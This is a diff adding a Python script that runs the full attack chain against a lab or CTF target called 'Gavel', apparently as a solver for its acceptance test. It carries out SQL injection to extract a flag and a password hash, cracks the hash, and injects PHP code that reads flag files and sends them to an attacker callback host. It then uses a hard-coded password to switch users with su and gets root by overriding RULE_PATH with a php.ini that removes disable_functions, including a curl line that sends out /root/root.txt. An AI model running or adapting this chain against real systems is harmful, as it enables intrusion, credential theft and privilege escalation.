@@ -1,0 +1,155 @@
+#!/usr/bin/env python3
+"""Independent network attacker for the Gavel four-Flag acceptance."""
+import crypt
+import html
+import http.server
+import json
+import os
+import re
+import threading
+import time
+import urllib.parse
+import urllib.request
+import urllib.error
+import http.cookiejar
+
+EXPECTED = {
+    "flag01": os.environ["EXPECTED_FLAG01"],
+    "web": os.environ["EXPECTED_WEB_FLAG"],
+    "user": os.environ["EXPECTED_USER_FLAG"],
+    "root": os.environ["EXPECTED_ROOT_FLAG"],
+}
+TARGET = os.environ.get("TARGET_URL", "http://gavel-target")
+CALLBACK = "http://gavel-attacker:8000/cb"
+received = {}
+
+class Callback(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        values = urllib.parse.parse_qs(urllib.parse.urlsplit(self.path).query)
+        if "flag" in values:
+            received[values["flag"][0].strip()] = True
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"ok")
+    def log_message(self, *_):
+        pass
+
+server = http.server.ThreadingHTTPServer(("0.0.0.0", 8000), Callback)
+threading.Thread(target=server.serve_forever, daemon=True).start()
+time.sleep(0.2)
+
+jar = http.cookiejar.CookieJar()
+opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(jar))
+
+def request(path, data=None):
+    url = TARGET + path
+    payload = urllib.parse.urlencode(data).encode() if data is not None else None
+    req = urllib.request.Request(url, data=payload, headers={"User-Agent": "Gavel-Acceptance/1.0"})
+    try:
+        with opener.open(req, timeout=20) as response:
+            return response.read().decode("utf-8", "replace")
+    except urllib.error.HTTPError as exc:
+        body = exc.read().decode("utf-8", "replace")
+        raise RuntimeError(f"HTTP {exc.code} for {path}: {body[:500]}") from exc
+
+def assert_callback(key):
+    expected = EXPECTED[key]
+    for _ in range(50):
+        if expected in received:
+            print(f"PASS: exact {key} Flag callback", flush=True)
+            return
+        time.sleep(0.2)
+    raise RuntimeError(f"Did not receive {key} Flag callback; received keys={list(received)}")
+
+def table_values(page):
+    return [html.unescape(x) for x in re.findall(r"<td>(.*?)</td>", page, re.S)]
+
+def sqli(expression):
+    tick = chr(96)
+    params = {
+        "sort": r"\?;-- -",
+        "user_id": "x" + tick + " FROM (" + expression + ")y;-- -",
+    }
+    # Use POST, matching the original inventory form and source writeups.
+    return request("/inventory.php", params)
+
+def login(username, password):
+    page = request("/login.php", {"username": username, "password": password})
+    if "Invalid username or password" in page:
+        raise RuntimeError(f"Login failed for {username}")
+
+def set_rule(rule):
+    request("/admin.php", {"auction_id": "1", "rule": rule, "message": "Rule accepted"})
+
+def bid(amount):
+    response = request("/includes/bid_handler.php", {"auction_id": "1", "bid_amount": str(amount)})
+    try:
+        result = json.loads(response)
+    except json.JSONDecodeError as exc:
+        raise RuntimeError(f"Bid endpoint returned non-JSON: {response[:500]}") from exc
+    if not result.get("success"):
+        raise RuntimeError(f"Bid {amount} failed: {result}")
+
+print("[1/4] Register and authenticate a normal user", flush=True)
+request("/register.php", {"username": "student", "password": "student-pass-2026"})
+login("student", "student-pass-2026")
+
+print("[1/4] Extract Flag 01 through the PDO sort/user_id injection", flush=True)
+tick = chr(96)
+flag_expr = "SELECT flag AS " + tick + "'x" + tick + " FROM challenge_secrets WHERE name=0x696e76656e746f72795f6175646974"
+page = sqli(flag_expr)
+values = table_values(page)
+flag01 = next((v for v in values if v.startswith("TTP{")), None)
+if flag01 != EXPECTED["flag01"]:
+    raise RuntimeError(f"SQLi returned unexpected Flag 01: {values!r}; page={page[:1200]!r}")
+print("PASS: Flag 01 extracted from challenge_secrets over HTTP", flush=True)
+
+print("[2/4] Extract auctioneer hash and recover the lab credential", flush=True)
+user_expr = "SELECT concat(username,0x3a,password) AS " + tick + "'x" + tick + " FROM users WHERE username=0x61756374696f6e656572"
+page = sqli(user_expr)
+values = table_values(page)
+row = next((v for v in values if v.startswith("auctioneer:")), None)
+if not row:
+    raise RuntimeError(f"Could not extract auctioneer record: {values!r}; page={page[:1200]!r}")
+password_hash = row.split(":", 1)[1]
+password = next((candidate for candidate in ("password", "auctioneer", "midnight1", "letmein")
+                 if crypt.crypt(candidate, password_hash) == password_hash), None)
+if password != "midnight1":
+    raise RuntimeError(f"Could not recover auctioneer password from extracted hash {password_hash!r}")
+login("auctioneer", password)
+
+print("[2/4] Trigger the real Runkit rule through a bid and read Flag 02 as www-data", flush=True)
+rule = "$f=trim(file_get_contents('/opt/gavel/flags/web.txt')); file_get_contents('" + CALLBACK + "?flag='.urlencode($f)); return true;"
+set_rule(rule)
+bid(101)
+assert_callback("web")
+
+print("[3/4] Use a PTY-backed su transition and read auctioneer's Flag 03", flush=True)
+user_rule = (
+    '$o=shell_exec("echo \'midnight1\' | script -qec \'su -s /bin/sh auctioneer -c \\"cat /home/auctioneer/user.txt\\"\' /dev/null");'
+    'preg_match(\'/TTP\\{[a-z2-7]{16}\\}/\', $o, $m);'
+    'if(isset($m[0])) file_get_contents(\'' + CALLBACK + '?flag=\'.urlencode($m[0]));'
+    'return true;'
+)
+set_rule(user_rule)
+bid(102)
+assert_callback("user")
+
+print("[4/4] Submit YAML via native gavel-util and exploit gaveld RULE_PATH as root", flush=True)
+root_rule = (
+    '$ini="engine=On\\nopen_basedir=\\ndisable_functions=\\n";'
+    "file_put_contents('/dev/shm/gavel.ini',$ini);"
+    '$yaml="name: Root Proof\\ndescription: Verify privileged rule\\nimage: https://example.invalid/root.png\\nprice: 10000\\nrule_msg: accepted\\nrule: |\\n  system(\'curl -fsS -G --data-urlencode flag@/root/root.txt ' + CALLBACK + '\');\\n  return true;\\n";'
+    "file_put_contents('/dev/shm/root.yaml',$yaml);"
+    'system("echo \'midnight1\' | su -s /bin/sh auctioneer -c \'RULE_PATH=/dev/shm/gavel.ini /usr/local/bin/gavel-util submit /dev/shm/root.yaml\'");'
+    "return true;"
+)
+set_rule(root_rule)
+bid(103)
+assert_callback("root")
+
+for key, value in EXPECTED.items():
+    if value not in received:
+        raise RuntimeError(f"Flag callback missing: {key}")
+print("PASS: Gavel SQLi -> Runkit www-data -> su auctioneer -> native gaveld RULE_PATH root; all four exact Flags verified", flush=True)
+server.shutdown()
